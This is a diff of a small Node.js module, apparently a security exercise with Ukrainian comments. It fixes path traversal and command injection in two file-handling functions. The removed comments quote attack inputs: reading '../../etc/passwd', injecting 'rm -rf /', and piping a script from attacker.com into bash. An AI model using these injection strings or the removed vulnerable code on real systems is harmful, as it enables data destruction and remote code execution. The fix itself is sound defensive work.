@@ -1,21 +1,26 @@
-const fs   = require('fs');
+const fs = require('fs');
 const path = require('path');
-const { execSync } = require('child_process');
+const { execFileSync } = require('child_process');
 
-// ВРАЗЛИВІСТЬ 5 — Path Traversal
-// Атака: filename = "../../etc/passwd"
-// Дозволяє читати будь-який файл на сервері
+// ВИПРАВЛЕННЯ: Path Traversal
 function readFile(filename) {
-  const filePath = './uploads/' + filename;  // немає нормалізації!
+  const uploadsDir = path.resolve('./uploads');
+  const filePath = path.resolve('./uploads/', filename);
+  if (!filePath.startsWith(uploadsDir + path.sep)) {
+    throw new Error('Access denied');
+  }
   return fs.readFileSync(filePath, 'utf8');
 }
 
-// ВРАЗЛИВІСТЬ 6 — Remote Code Execution (RCE) через exec
-// Атака: filename = "file.txt; rm -rf /"
-// Або:   filename = "file.txt && curl attacker.com/shell.sh | bash"
+// ВИПРАВЛЕННЯ: Command Injection — execFileSync з масивом
 function convertFile(filename) {
-  const cmd = 'convert ./uploads/' + filename + ' ./output/result.png';
-  return execSync(cmd);  // пряме виконання shell-команди з user input!
+  if (!/^[a-zA-Z0-9_\-]+\.(jpg|png|gif)$/.test(filename)) {
+    throw new Error('Invalid filename');
+  }
+  execFileSync('convert', [
+    path.join('./uploads', filename),
+    './output/result.png'
+  ]);
 }
 
 module.exports = { readFile, convertFile };
